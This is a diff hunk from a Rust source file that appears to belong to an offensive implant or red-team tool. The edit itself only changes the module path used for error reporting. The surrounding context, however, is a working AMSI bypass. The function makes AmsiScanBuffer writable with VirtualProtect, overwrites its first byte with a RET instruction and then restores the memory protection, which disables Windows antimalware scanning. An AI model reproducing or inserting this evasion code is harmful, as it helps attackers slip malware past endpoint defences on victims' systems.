@@ -19,12 +19,12 @@ pub fn amsi_bypass() -> Result<String, String> {
     }
     let mut old = 0u32;
     if unsafe { VirtualProtect(scan as *mut c_void, 1, 0x40, &mut old) } == 0 {
-        return Err(format!("VirtualProtect failed: {}", crate::migrate::last_error()));
+        return Err(format!("VirtualProtect failed: {}", crate::migrate::windows::last_error()));
     }
     unsafe { core::ptr::write_volatile(scan as *mut u8, 0xC3); }
     let mut old2 = old;
     if unsafe { VirtualProtect(scan as *mut c_void, 1, old, &mut old2) } == 0 {
-        return Err(format!("VirtualProtect restore failed: {}", crate::migrate::last_error()));
+        return Err(format!("VirtualProtect restore failed: {}", crate::migrate::windows::last_error()));
     }
     Ok("wipe.evasion.amsi: AmsiScanBuffer blunted (first byte RET)".to_string())
 }
